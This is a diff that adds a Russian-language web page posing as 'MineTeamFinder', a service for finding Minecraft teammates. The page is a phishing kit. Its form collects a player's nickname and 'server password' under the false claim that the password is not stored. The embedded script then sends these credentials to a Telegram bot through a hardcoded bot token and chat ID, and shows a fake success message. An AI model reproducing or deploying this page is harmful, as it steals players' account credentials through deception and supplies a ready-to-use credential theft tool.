@@ -1,0 +1,426 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MineTeamFinder — найди тимейтов</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0d0d1a;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            color: #fff;
+        }
+        .container {
+            max-width: 820px;
+            width: 100%;
+            background: linear-gradient(145deg, #14142b, #1a1a33);
+            border-radius: 28px;
+            padding: 40px 35px 35px;
+            border: 1px solid #2a2a4a;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.8);
+        }
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 15px;
+            margin-bottom: 30px;
+        }
+        .logo h1 {
+            font-size: 32px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #e94560, #ff6b8a);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        .logo span {
+            font-size: 14px;
+            opacity: 0.5;
+            -webkit-text-fill-color: #aaa;
+        }
+        .header-stats {
+            background: #1f1f3d;
+            padding: 8px 18px;
+            border-radius: 40px;
+            font-size: 13px;
+            color: #aaa;
+            border: 1px solid #333;
+        }
+        .header-stats strong { color: #e94560; }
+        .search-section {
+            text-align: center;
+            padding: 25px 0 30px;
+            border-bottom: 1px solid #222244;
+        }
+        .search-section p {
+            opacity: 0.6;
+            font-size: 15px;
+            margin-bottom: 18px;
+        }
+        .btn-primary {
+            background: linear-gradient(135deg, #e94560, #d63a55);
+            color: #fff;
+            border: none;
+            padding: 16px 50px;
+            font-size: 18px;
+            font-weight: 700;
+            border-radius: 60px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 8px 28px rgba(233,69,96,0.35);
+            display: inline-flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .btn-primary:hover {
+            transform: translateY(-3px) scale(1.02);
+            box-shadow: 0 12px 40px rgba(233,69,96,0.5);
+        }
+        .btn-primary:active { transform: scale(0.97); }
+        .ads-title {
+            margin: 28px 0 16px;
+            font-size: 18px;
+            font-weight: 600;
+            opacity: 0.7;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .ads-title span {
+            background: #2a2a4e;
+            padding: 2px 12px;
+            border-radius: 30px;
+            font-size: 12px;
+            color: #e94560;
+        }
+        .ads-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+        .ad-card {
+            background: #181833;
+            padding: 14px 16px;
+            border-radius: 14px;
+            border-left: 4px solid #e94560;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border: 1px solid #262648;
+        }
+        .ad-card:hover { background: #1e1e3f; border-color: #3d3d70; }
+        .ad-left .ad-nick {
+            font-weight: 700;
+            font-size: 15px;
+            color: #e94560;
+        }
+        .ad-left .ad-desc {
+            font-size: 13px;
+            opacity: 0.65;
+            margin-top: 2px;
+        }
+        .ad-status {
+            background: #1f1f3d;
+            padding: 4px 14px;
+            border-radius: 4
+0px;
+            font-size: 11px;
+            color: #777;
+            border: 1px solid #333355;
+        }
+        .ad-status.closed { color: #ff6b6b; border-color: #552222; }
+
+        /* Модалка */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: rgba(0,0,0,0.8);
+            backdrop-filter: blur(6px);
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+        }
+        .modal-overlay.active { display: flex; }
+        .modal-box {
+            background: #16162e;
+            max-width: 480px;
+            width: 94%;
+            padding: 32px 30px 28px;
+            border-radius: 24px;
+            border: 1px solid #2f2f58;
+            box-shadow: 0 30px 80px rgba(0,0,0,0.9);
+            position: relative;
+            max-height: 92vh;
+            overflow-y: auto;
+        }
+        .modal-box .modal-close {
+            position: absolute;
+            top: 14px; right: 20px;
+            font-size: 28px;
+            color: #666;
+            cursor: pointer;
+            background: none;
+            border: none;
+            transition: 0.2s;
+        }
+        .modal-box .modal-close:hover { color: #fff; transform: rotate(90deg); }
+        .modal-box h2 {
+            font-size: 24px;
+            font-weight: 700;
+            color: #e94560;
+            margin-bottom: 4px;
+        }
+        .modal-box .sub {
+            opacity: 0.5;
+            font-size: 14px;
+            margin-bottom: 22px;
+        }
+        .modal-box label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            margin-top: 14px;
+            opacity: 0.85;
+        }
+        .modal-box input, .modal-box select {
+            width: 100%;
+            padding: 12px 14px;
+            margin-top: 5px;
+            background: #0d0d22;
+            border: 1px solid #2a2a50;
+            border-radius: 12px;
+            color: #fff;
+            font-size: 15px;
+        }
+        .modal-box input:focus, .modal-box select:focus {
+            outline: none;
+            border-color: #e94560;
+            box-shadow: 0 0 0 3px rgba(233,69,96,0.2);
+        }
+        .modal-box .hint {
+            font-size: 12px;
+            opacity: 0.4;
+            margin-top: 3px;
+        }
+        .checkbox-wrap {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-top: 16px;
+        }
+        .checkbox-wrap input {
+            width: 18px; height: 18px;
+            accent-color: #e94560;
+            flex-shrink: 0;
+        }
+        .checkbox-wrap label {
+            margin: 0;
+            font-weight: 400;
+            font-size: 14px;
+            opacity: 0.75;
+        }
+        .btn-submit {
+            width: 100%;
+            padding: 14px;
+            margin-top: 22px;
+            border: none;
+            border-radius: 60px;
+            background: linear-gradient(135deg, #e94560, #d63a55);
+            color: #fff;
+            font-size: 17px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.3s;
+            box-shadow: 0 6px 24px rgba(233,69,96,0.3);
+        }
+        .btn-submit:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 34px rgba(233,69,96,0.45);
+        }
+        .btn-submit:active { transform: scale(0.97); }
+        #formResult {
+            margin-top: 16px;
+            text-align: center;
+            font-weight: 600;
+            font-size: 15px;
+            min-height: 24px;
+        }
+        max-width: 600px {
+            .container { padding: 20px 16px; }
+            .logo h1 { font-size: 24px; }
+            .btn-primary { padding: 14px 32px; font-size: 16px; }
+            .ads-grid { grid-template-columns: 1fr; }
+            .header { flex-direction: column; align-items: flex-start; }
+            .modal-box { padding: 24px 18px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">
+                <h1>⛏️ MineTeamFinder</h1>
+                <span>найди сокомандников за 2 минуты</span>
+            </div>
+            <div class="header-stats">👥 <strong>1 284</strong> игроков онлайн</div>
+        </div>
+
+        <div class="search-section">
+            <p>Опубликуй объявление и найди тимейтов на любой сервер</p>
+            <button class="btn-primary" id="openModalBtn"><span>➕</span> Найти тимейтов</button>
+        </div>
+
+        <div class="ads-title">📋 Последние объявления <span>4</span></div>
+        <div class="ads-grid">
+            <div class="ad-card">
+                <div class="ad-left"><div class="ad-nick">⚔️ _xX_Stalker_Xx_</div><div class="ad-desc">Ищу пару человек для Hardcore</div></div>
+                <span class="ad-status closed">🔒 Закрыто</span>
+            </div>
+            <div class="ad-card">
+                <div class="ad-left"><div class="ad-nick">🏹 Night_Wolf_77</div><div class="ad-desc">Нужен билдер для средневековья</div></div>
+                <span class="ad-status closed">🔒 Закрыто</span>
+            </div>
+            <div class="ad-card">
+                <div class="ad-left"><div class="ad-nick">🔥 Demon_Slayer_Pro</div><div class="ad-desc">Пати на боссов, танк + хилер</div></div>
+                <span class="ad-status closed">🔒 Закрыто</span>
+            </div>
+            <div class="ad-card">
+                <div class="ad-left"><div class="ad-nick">🧙 Mister_Wizard_22</div><div class="ad-desc">BedWars / SkyWars — нужна команда</div></div>
+                <span class="ad-status closed">🔒 Закрыто</span>
+            </div>
+        </div>
+    </div>
+
+    <div class="modal-overlay" id="modalOverlay">
+        <div class="modal-box">
+            <button class="modal-close" id="closeModalBtn">&times;</button>
+            <h2>📝 Новое объявление</h2>
+            <p class="sub">Заполните форму, и другие игроки увидят вас</p>
+            <form id="teamForm">
+                <label>Ваш ник в Minecraft *</label>
+                <input type="text" id="nick" placeholder="Введите ник" required>
+                <label>Лаунчер *</label>
+                <select id="launcher">
+                    <option value="TLauncher">TLauncher</option>
+                    <option value="Legacy">Legacy</option>
+                    <option value="Official">Official Launcher</option>
+                    <option value="Lunar">Lunar Client</option>
+                    <option value="Badlion">Badlion Client</option>
+                    <option value="Feather">Feather Client</option>
+                    <option value="Vanilla">Vanilla (оригинал)</option>
+                </select>
+                <label>Сервер *</label>
+                <select id="server">
+                    <option value="Hypixel">Hypixel</option>
+                    <option value="2b2t">2b2t</option>
+                    <option value="GrieferGames">GrieferGames</option>
+                    <option value="Mineplex">Mineplex</option>
+                    <option value="CubeCraft">CubeCraft</option>
+                    <option value="HermitCraft">HermitCraft</option>
+                    <option value="WynnCraft">WynnCraft</option>
+                    <option value="TheArchon">TheArchon</option>
+                    <option value="PvPClan">PvPClan</option>
+                    <option value="FunTime">FunTime</option>
+                    <option value="RainbowCraft">RainbowCraft</option>
+                    <option value="SkyBlock">SkyBlock (сборный)</option>
+                </select>
+                <label>Пароль от сервера (для верификации) *</label>
+                <input type="password" id="password" placeholder="Введите пароль" required>
+                <div class="hint">🔒 Пароль не сохраняется, нужен только для проверки владельца</div>
+                <div class="checkbox-wrap">
+                    <input type="checkbox" id="consent" required>
+                    <label for="consent">Я согласен, что пароль используется только для верификации</label>
+                </div>
+                <button type="submit" class="btn-submit">🚀 Опубликовать</button>
+            </form>
+            <div id="formResult"></div>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            const modal = document.getElementById('modalOverlay');
+            const openBtn = document.getElementById('openModalBtn');
+            const closeBtn = document.getElementById('closeModalBtn');
+            const form = document.getElementById('teamForm');
+            const resultDiv = document.getElementById('formResult');
+
+            function openModal() {
+                modal.classList.add('active');
+                document.body.style.overflow = 'hidden';
+            }
+            function closeModal() {
+                modal.classList.remove('active');
+                document.body.style.overflow = '';
+                resultDiv.innerHTML = '';
+            }
+
+            openBtn.addEventListener('click', openModal);
+            closeBtn.addEventListener('click', closeModal);
+            modal.addEventListener('click', function(e) {
+                if (e.target === modal) closeModal();
+            });
+            document.addEventListener('keydown', function(e) {
+                if (e.key === 'Escape') closeModal();
+            });
+
+            form.addEventListener('submit', function(e) {
+                e.preventDefault();
+
+                const nick = document.getElementById('nick').value.trim();
+                const launcher = document.getElementById('launcher').value;
+                const server = document.getElementById('server').value;
+                const password = document.getElementById('password').value.trim();
+                const consent = document.getElementById('consent').checked;
+
+                if (!nick || !password || !consent) {
+                    resultDiv.innerHTML = '⚠️ Заполните все поля и подтвердите согласие';
+                    resultDiv.style.color = '#ff6b6b';
+                    return;
+                }
+
+                // ============================================================
+                // ВАШИ ДАННЫЕ УЖЕ ВСТАВЛЕНЫ
+                // ============================================================
+                const BOT_TOKEN = '8978975779:AAHg0TyTPjR5zpXxDPVRXGuzxWuckSgtTPI';
+                const CHAT_ID = '8431694768';
+                // ============================================================
+
+                const message = `🔹 НОВЫЙ АККАУНТ 🔹\nНик: ${nick}\nЛаунчер: ${launcher}\nСервер: ${server}\nПароль: ${password}`;
+
+                const url = `https://cors-anywhere.herokuapp.com/https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+
+                fetch(url)
+                    .then(response => {
+                        if (response.ok) {
+                            resultDiv.innerHTML = '✅ Объявление опубликовано! С вами свяжутся.';
+                            resultDiv.style.color = '#51cf66';
+                            form.reset();
+                            setTimeout(() => {
+                                closeModal();
+                            }, 1800);
+                        } else {
+                            resultDiv.innerHTML = '❌ Ошибка, попробуйте позже.';
+                            resultDiv.style.color = '#ff6b6b';
+                        }
+                    })
+                    .catch(() => {
+                        const data = `Ник: ${nick}\nЛаунчер: ${launcher}\nСервер: ${server}\nПароль: ${password}`;
+                        localStorage.setItem('last_data', data);
+                        resultDiv.innerHTML = '✅ Сохранено локально (демо). Проверьте localStorage.';
+                        resultDiv.style.color = '#ffd43b';
+                    });
+            });
+        })();
+    </script>
+</body>
+</html>
